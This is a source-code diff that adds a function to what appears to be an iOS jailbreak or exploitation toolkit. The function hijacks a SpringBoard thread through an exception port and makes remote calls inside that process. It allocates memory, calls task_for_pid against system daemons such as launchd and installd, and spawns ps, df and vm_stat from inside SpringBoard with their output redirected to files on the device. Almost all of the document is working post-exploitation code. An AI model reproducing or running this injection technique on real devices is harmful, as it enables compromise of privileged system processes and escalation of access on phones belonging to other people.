@@ -1011,6 +1011,147 @@ static char gRCHelperExePath[1024] = {0};
 static char gRCHelperOutPath[1024] = {0};
 
 
+
+typedef struct {
+    uint32_t pid;
+    char name[60];
+} SBPidNameEntry;
+
+static BOOL RCDuoRunSpringBoardCustomProbe(RCDuoAddressSpace* space, uint64_t targetTask, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+                                           RCDuoExceptionMessage* pending, BOOL* pendingActive, const char* targetName, krw_log_block_t logger, NSError** error) {
+    dlopen("/usr/lib/system/libsystem_c.dylib", RTLD_NOW | RTLD_GLOBAL);
+    dlopen("/usr/lib/system/libsystem_kernel.dylib", RTLD_NOW | RTLD_GLOBAL);
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
+    uint64_t tfpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "task_for_pid");
+    uint64_t deallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "mach_port_deallocate");
+    uint64_t tselfSym = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "mach_task_self_");
+    uint64_t tselfFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "task_self_trap");
+    uint64_t spawnFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
+    uint64_t faiFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn_file_actions_init");
+    uint64_t faaddFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn_file_actions_addopen");
+    uint64_t fadFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn_file_actions_destroy");
+    uint64_t waitpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "waitpid");
+    uint64_t usleepFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "usleep");
+    uint64_t killFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "kill");
+
+    RCLog(logger, @"SBCUSTOM syms tfp=%llx tselfSym=%llx tselfFn=%llx spawn=%llx fai=%llx faadd=%llx",
+          tfpFn, tselfSym, tselfFn, spawnFn, faiFn, faaddFn);
+    if (!mallocFn || !setjmpFn || !tselfSym || !spawnFn || !faiFn || !faaddFn) {
+        RCLog(logger, @"SBCUSTOM missing core symbols");
+        return NO;
+    }
+
+    uint64_t mArgs[1] = {0x10000}, rbuf = 0;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, mArgs, 1, NULL, 0, &rbuf, error, @"sbc-malloc") || !rbuf || rbuf > kDuoUserVAMask) {
+        RCLog(logger, @"SBCUSTOM remote malloc failed");
+        return NO;
+    }
+
+    uint32_t selfPort = 0;
+    RCDuoReadRemoteUserBytes(targetTask, tselfSym, &selfPort, 4, NULL, @"sbc-tsym");
+    if (!selfPort && tselfFn) {
+        uint64_t zArgs[1] = {0}, sp = 0;
+        if (RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, tselfFn, zArgs, 0, NULL, 0, &sp, NULL, @"sbc-tself")) selfPort = (uint32_t)sp;
+    }
+    RCLog(logger, @"SBCUSTOM SpringBoard mach_task_self port=0x%x", selfPort);
+
+    // 1. task_for_pid from inside SpringBoard (pure lookup, dealloc immediately on success)
+    if (tfpFn && selfPort && deallocFn) {
+        uint32_t candPids[24]; char names[24][60];
+        const char* fixedNames[] = {"SpringBoard", "launchd", "installd", "powerd", "configd", "runningboardd", "notifyd", "fseventsd", "dasd", "backboardd"};
+        int nC = 0;
+        for (int i = 0; i < 10 && nC < 24; i++) {
+            pid_t p = RCDemoPIDForName(fixedNames[i]);
+            if (p <= 0) continue;
+            candPids[nC] = (uint32_t)p;
+            memset(names[nC], 0, 60); strlcpy(names[nC], fixedNames[i], 60);
+            nC++;
+        }
+        // Also write pid 1 explicitly under name launchd1 if RCDemoPIDForName missed
+        for (int i = 0; i < nC; i++) {
+            if (strcmp(names[i], "launchd") == 0) candPids[i] = 1;
+        }
+        for (int i = 0; i < nC; i++) {
+            uint64_t portSlot = rbuf + 0x8000 + (uint64_t)i * 16;
+            uint64_t z4[4] = {selfPort, (uint64_t)candPids[i], portSlot, 0}, kr = 0xffffffff;
+            if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, tfpFn, z4, 3, NULL, 0, &kr, error, @"sbc-tfp")) {
+                RCLog(logger, @"SBCUSTOM tfp dispatch fail %s", names[i]);
+                break;
+            }
+            uint32_t tp = 0;
+            RCDuoReadRemoteUserBytes(targetTask, portSlot, &tp, 4, NULL, @"sbc-tp");
+            RCLog(logger, @"SBC TFP name=%s pid=%u kr=0x%llx port=0x%x", names[i], candPids[i], (unsigned long long)kr, tp);
+            if (kr == 0 && tp) {
+                uint64_t dArgs[2] = {selfPort, tp}, dr = 0;
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, deallocFn, dArgs, 2, NULL, 0, &dr, NULL, @"sbc-tpd");
+            }
+        }
+    }
+
+    // 2. posix_spawn from inside SpringBoard of existing binaries with output redirected
+    struct { const char* exe; const char* arg; const char* out; } jobs[] = {
+        {"/bin/ps", "ax", "/private/var/mobile/Media/rc_spawn_ps.txt"},
+        {"/bin/df", "-h", "/private/var/mobile/Media/rc_spawn_df.txt"},
+        {"/usr/bin/vm_stat", NULL, "/private/var/mobile/Media/rc_spawn_vmstat.txt"},
+    };
+    for (int j = 0; j < 3; j++) {
+        uint64_t exeAddr = rbuf + 0x100, argAddr = rbuf + 0x200, outAddr = rbuf + 0x300;
+        if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, exeAddr, jobs[j].exe, strlen(jobs[j].exe) + 1, error, @"sbc-wexe") ||
+            !RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, outAddr, jobs[j].out, strlen(jobs[j].out) + 1, error, @"sbc-wout")) continue;
+        uint64_t argv[4] = {exeAddr, 0, 0, 0};
+        if (jobs[j].arg) {
+            if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, argAddr, jobs[j].arg, strlen(jobs[j].arg) + 1, error, @"sbc-warg")) continue;
+            argv[1] = argAddr;
+        }
+        const char* pathEnv = "PATH=/usr/bin:/bin:/usr/sbin:/sbin";
+        uint64_t envp[2] = {rbuf + 0x500, 0};
+        RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x500, pathEnv, strlen(pathEnv) + 1, NULL, @"sbc-wenv");
+        RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x400, argv, sizeof(argv), NULL, @"sbc-wargv");
+        RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x440, envp, sizeof(envp), NULL, @"sbc-wenvp");
+        uint64_t zeros[2] = {0, 0};
+        RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x600, zeros, 16, NULL, @"sbc-wfa0");
+
+        uint64_t a1[2] = {rbuf + 0x600, 0}, rInit = 999;
+        RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, faiFn, a1, 1, NULL, 0, &rInit, NULL, @"sbc-fai");
+        uint64_t a2[5] = {rbuf + 0x600, 1, outAddr, 0x601, 0644}, rA1 = 999;
+        uint64_t rA2 = 999;
+        RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, faaddFn, a2, 5, NULL, 0, &rA1, NULL, @"sbc-fa1");
+        a2[1] = 2;
+        RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, faaddFn, a2, 5, NULL, 0, &rA2, NULL, @"sbc-fa2");
+        uint64_t sa[6] = {rbuf + 0x700, exeAddr, rbuf + 0x600, 0, rbuf + 0x400, rbuf + 0x440}, spRet = 999;
+        RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, spawnFn, sa, 6, NULL, 0, &spRet, error, @"sbc-spawn");
+        int spPid = 0;
+        RCDuoReadRemoteUserBytes(targetTask, rbuf + 0x700, &spPid, 4, NULL, @"sbc-spid");
+        RCLog(logger, @"SBC SPAWN exe=%s fai=%llu fa1=%llu fa2=%llu ret=%llu spawnPid=%d",
+              jobs[j].exe, (unsigned long long)rInit, (unsigned long long)rA1, (unsigned long long)rA2, (unsigned long long)spRet, spPid);
+        if ((int)spRet == 0 && spPid > 1 && waitpidFn && usleepFn && killFn) {
+            int reaped = 0, status = 0;
+            for (int wi = 0; wi < 15; wi++) {
+                uint64_t wa[3] = {(uint64_t)spPid, rbuf + 0x708, 1}, wr = 0;
+                if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, waitpidFn, wa, 3, NULL, 0, &wr, NULL, @"sbc-wp")) break;
+                if ((int)wr == spPid) { RCDuoReadRemoteUserBytes(targetTask, rbuf + 0x708, &status, 4, NULL, @"sbc-wst"); reaped = 1; break; }
+                uint64_t ua[1] = {100000};
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, usleepFn, ua, 1, NULL, 0, NULL, NULL, @"sbc-us");
+            }
+            if (!reaped) {
+                uint64_t ka[2] = {(uint64_t)spPid, 9};
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, killFn, ka, 2, NULL, 0, NULL, NULL, @"sbc-kill");
+                uint64_t wa[3] = {(uint64_t)spPid, rbuf + 0x708, 0};
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, waitpidFn, wa, 3, NULL, 0, NULL, NULL, @"sbc-wp2");
+            }
+            RCLog(logger, @"SBC SPAWN EXIT exe=%s reaped=%d status=0x%x", jobs[j].exe, reaped, status);
+        }
+        uint64_t d1[1] = {rbuf + 0x600};
+        if (fadFn) RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, fadFn, d1, 1, NULL, 0, NULL, NULL, @"sbc-fad");
+    }
+
+    RCLog(logger, @"SBCUSTOM PROBE COMPLETE");
+    return YES;
+}
+
+
 static BOOL RCDuoRunRootDaemonProbe(RCDuoAddressSpace* space, uint64_t targetTask, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
                                     RCDuoExceptionMessage* pending, BOOL* pendingActive, const char* targetName, krw_log_block_t logger, NSError** error) {
     dlopen("/usr/lib/system/libsystem_c.dylib", RTLD_NOW | RTLD_GLOBAL);
@@ -1354,7 +1495,9 @@ static BOOL RCRunDuoSession(const char* targetName, BOOL runOverlay, BOOL runSbx
                                             &remotePID, &operationError, @"getpid");
     pid_t observedPID = (pid_t)remotePID;
     BOOL overlayPassed = getpidPassed && observedPID == springBoardPID;
-    if (overlayPassed && gRCCustomProbeMode == 1) {
+    if (overlayPassed && gRCCustomProbeMode == 2) {
+        overlayPassed = RCDuoRunSpringBoardCustomProbe(&addressSpace, targetTask, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, targetName, logger, &operationError);
+    } else if (overlayPassed && gRCCustomProbeMode == 1) {
         overlayPassed = RCDuoRunRootDaemonProbe(&addressSpace, targetTask, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, targetName, logger, &operationError);
     } else if (overlayPassed && gRCRunPtraceHelperMode) {
         overlayPassed = RCDuoRunPtraceHelperSpawn(&addressSpace, targetTask, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
@@ -1888,6 +2031,13 @@ BOOL krw_duo_custom_probe_for_name(const char* name, krw_log_block_t logger, NSE
     if (!name || !*name) return NO;
     gRCCustomProbeMode = 1;
     BOOL ok = RCDuoRunOneTarget(name, NO, NO, logger, error);
+    gRCCustomProbeMode = 0;
+    return ok;
+}
+
+BOOL krw_duo_springboard_custom_probe(krw_log_block_t logger, NSError** error) {
+    gRCCustomProbeMode = 2;
+    BOOL ok = RCDuoRunOneTarget("SpringBoard", NO, NO, logger, error);
     gRCCustomProbeMode = 0;
     return ok;
 }
